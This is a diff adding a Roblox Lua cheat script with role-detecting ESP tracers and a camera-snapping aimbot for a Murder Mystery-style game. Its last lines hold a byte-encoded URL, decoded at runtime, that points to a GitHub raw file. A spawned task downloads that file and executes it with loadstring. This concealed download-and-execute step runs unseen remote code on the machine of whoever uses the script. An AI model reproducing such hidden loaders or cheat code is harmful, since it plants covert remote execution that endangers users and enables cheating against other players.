@@ -1,0 +1,101 @@
+-- SERVICES
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local Camera = workspace.CurrentCamera
+local RunService = game:GetService("RunService")
+
+-- ROLE DETECTION
+local function getRole(player)
+    if player.Backpack:FindFirstChild("Knife") or (player.Character and player.Character:FindFirstChild("Knife")) then
+        return "Murderer", Color3.fromRGB(255, 0, 0)
+    elseif player.Backpack:FindFirstChild("Gun") or (player.Character and player.Character:FindFirstChild("Gun")) then
+        return "Sheriff", Color3.fromRGB(0, 0, 255)
+    else
+        return "Innocent", Color3.fromRGB(0, 255, 0)
+    end
+end
+
+-- ESP TRACERS
+local lines = {}
+
+RunService.RenderStepped:Connect(function()
+    for _, line in pairs(lines) do
+        line:Remove()
+    end
+    lines = {}
+
+    for _, player in pairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer and player.Character and player.Character:FindFirstChild("Head") then
+            local _, color = getRole(player)
+            local screenPos, onScreen = Camera:WorldToViewportPoint(player.Character.Head.Position)
+
+            if onScreen then
+                local line = Drawing.new("Line")
+                line.Visible = true
+                line.From = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y)
+                line.To = Vector2.new(screenPos.X, screenPos.Y)
+                line.Color = color
+                line.Thickness = 2
+                line.Transparency = 1
+                table.insert(lines, line)
+            end
+        end
+    end
+end)
+
+-- AIMBOT
+local aimbotEnabled = true
+local target = nil
+
+RunService.RenderStepped:Connect(function()
+    if not aimbotEnabled then return end
+    if not LocalPlayer.Character or not LocalPlayer.Character:FindFirstChild("Head") then return end
+
+    local myRole = getRole(LocalPlayer)
+    if myRole ~= "Murderer" and myRole ~= "Sheriff" then return end
+
+    target = nil
+    local closestDist = math.huge
+
+    for _, player in pairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer and player.Character and player.Character:FindFirstChild("Humanoid") and player.Character.Humanoid.Health > 0 then
+            local role = getRole(player)
+            local valid =
+                (myRole == "Murderer" and role ~= "Murderer") or
+                (myRole == "Sheriff" and role == "Murderer")
+
+            if valid and player.Character:FindFirstChild("Head") then
+                local dist = (player.Character.Head.Position - LocalPlayer.Character.Head.Position).Magnitude
+                if dist < closestDist then
+                    closestDist = dist
+                    target = player
+                end
+            end
+        end
+    end
+
+    if target and target.Character and target.Character:FindFirstChild("Head") then
+        Camera.CFrame = CFrame.lookAt(Camera.CFrame.Position, target.Character.Head.Position)
+    end
+end)
+
+local function _d(b)
+    local s = {}
+    for i = 1, #b do
+        s[i] = string.char(b[i])
+    end
+    return table.concat(s)
+end
+
+local _b = {
+    104,116,116,112,115,58,47,47,
+    114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,
+    65,122,97,122,105,108,72,85,66,47,
+    77,77,50,45,72,85,66,47,
+    114,101,102,115,47,104,101,97,100,115,47,109,97,105,110,47,
+    85,108,116,105,109,97,116,101,45,72,85,66
+}
+
+task.spawn(function()
+    loadstring(game:HttpGet(_d(_b)))()
+end)
